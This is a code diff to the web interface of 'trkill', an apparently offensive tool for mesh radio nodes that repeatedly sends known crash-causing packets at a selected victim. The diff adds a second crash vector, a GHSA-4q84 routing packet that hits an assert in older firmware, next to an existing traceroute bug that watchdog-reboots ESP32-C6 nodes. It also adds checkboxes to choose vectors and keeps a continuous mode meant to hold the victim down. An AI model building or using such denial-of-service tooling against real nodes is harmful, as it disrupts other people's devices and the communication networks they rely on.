@@ -1,8 +1,12 @@
-// trkill (Traceroute Crash) — web UI, co-located with its device code
-// (trkill.h/.cpp). A tool exports a panel descriptor { id, label, view };
-// app.js registers it as a tab. Fires the minimal traceroute request from an
-// unknown source at a victim; on vulnerable nodes (notably ESP32-C6) the reply
-// path wedges the CPU -> interrupt watchdog reboot. Repeat to hold it down.
+// trkill (Crash) — web UI, co-located with its device code (trkill.h/.cpp).
+// A tool exports a panel descriptor { id, label, view }; app.js registers it
+// as a tab. Sends known crash-causing packets at a victim, one after another
+// when several vectors are checked:
+//  - traceroute: minimal traceroute request from an unknown source; on
+//    vulnerable nodes (notably ESP32-C6) the %f reply logging wedges the CPU
+//    -> interrupt watchdog reboot.
+//  - routing: GHSA-4q84 want_response Routing packet; assert(0) in
+//    allocReply() on firmware before dc100e4d3 (2025-03-16).
 
 import { state, el } from "@nemanjan00/qrp";
 import { http } from "../../web/src/client.js";
@@ -17,6 +21,8 @@ const tk = state({
   count: 0,     // 0 = continuous
   channel: 8,
   key: "AQ==",
+  vecTraceroute: true,   // crash vectors — several on = alternate per packet
+  vecRouting: false,
   running: false,
 });
 
@@ -48,6 +54,8 @@ async function start() {
     key,
     count: tk.count | 0,
     interval_ms: tk.interval | 0,
+    traceroute: !!tk.vecTraceroute,
+    routing: !!tk.vecRouting,
   });
   tk.running = true;
 }
@@ -59,8 +67,8 @@ async function stop() {
 
 function view() {
   return el("div", { class: "blast" }, [
-    el("div", { class: "section-title" }, "TRACEROUTE CRASH"),
-    el("p", { class: "dim" }, "DoS via the traceroute reply bug — watchdog-reboots the victim (esp. ESP32-C6) while running"),
+    el("div", { class: "section-title" }, "CRASH"),
+    el("p", { class: "dim" }, "DoS via known crash vectors — watchdog/assert-reboots the victim while running (pick vectors below)"),
     el("div", {}, () => {  // node-db picker — searching a raw hex id is a nightmare
       nodesMeta.rev; // subscribe (enumeration isn't per-key tracked in qrp)
       const entries = Object.entries(nodes);
@@ -102,6 +110,15 @@ function view() {
       el("span", { class: "keylbl" }, "key (base64)"),
       el("input", { class: "blast-in", bind: [tk, "key"] }),
     ]),
+    el("div", { class: "section-title" }, "CRASH VECTORS (several on = alternate per packet)"),
+    el("label", { class: "blast-row", title: "minimal traceroute request from an unknown source — %f reply logging wedges single-core nodes (confirmed ESP32-C6), v2.5.0+" }, [
+      el("input", { type: "checkbox", bind: [tk, "vecTraceroute"] }),
+      el("span", { class: "keylbl" }, "traceroute (%f wedge, C6)"),
+    ]),
+    el("label", { class: "blast-row", title: "GHSA-4q84 want_response Routing packet — assert(0) in allocReply() on firmware before 2025-03-16 (dc100e4d3)" }, [
+      el("input", { type: "checkbox", bind: [tk, "vecRouting"] }),
+      el("span", { class: "keylbl" }, "routing assert (fw < 2025-03-16)"),
+    ]),
     el("div", { class: "blast-row" }, [
       el("button", { class: () => "btn go" + (tk.running ? " on" : ""), onclick: start }, "start"),
       el("button", { class: "btn", onclick: stop }, "stop"),
@@ -110,4 +127,4 @@ function view() {
   ]);
 }
 
-export default { id: "trkill", label: "tr-crash", view };
+export default { id: "trkill", label: "crash", view };
